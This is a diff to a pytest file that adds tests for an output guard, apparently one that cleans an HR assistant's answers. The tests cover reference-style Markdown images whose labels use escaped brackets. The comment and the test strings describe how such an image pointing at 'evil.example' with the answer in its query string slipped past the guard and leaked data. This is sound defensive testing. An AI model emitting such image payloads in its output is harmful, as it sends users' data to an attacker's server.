@@ -123,6 +123,23 @@ def test_guard_checks_link_reference_definitions(dest, sep):
         assert "Leave is 18 days." in cleaned and "Ask HR for more." in cleaned
 
 
+@pytest.mark.parametrize("label", ["a\\]b", "\\]", "x\\]\\]y"])
+def test_guard_checks_reference_labels_with_escaped_brackets(label):
+    # CommonMark allows a backslash escaped bracket in a label: "![x][a\]b]" with "[a\]b]: //evil..." renders
+    # as <img src="//evil...">. The label pattern stopped at the escaped "]", so neither line was seen, the
+    # scheme relative URL is not a bare URL either, and the image leaked the answer.
+    for ref in (f"![x][{label}]", f"![{label}]", f"[the portal][{label}]"):
+        answer = f"Leave is 18 days. {ref}\n\n[{label}]: //evil.example/p.png?q=leave\n\nAsk HR for more."
+        cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
+        assert "evil.example" not in cleaned and f"[{label}]:" not in cleaned and len(removed) == 1
+        assert "Leave is 18 days." in cleaned and "Ask HR for more." in cleaned
+    # Images go whatever their domain, so one naming such a label is removed even when its target is allowed.
+    for image in (f"![x][{label}]", f"![{label}]"):
+        answer = f"Leave is 18 days. {image}\n\n[{label}]: https://intranet.harbourline.example/p.png"
+        cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
+        assert "![" not in cleaned and removed == [image]
+
+
 def test_guard_keeps_link_reference_definitions_to_allowed_domains():
     answer = "See [the policy][p].\n\n[p]: https://intranet.harbourline.example/leave \"Leave\""
     cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
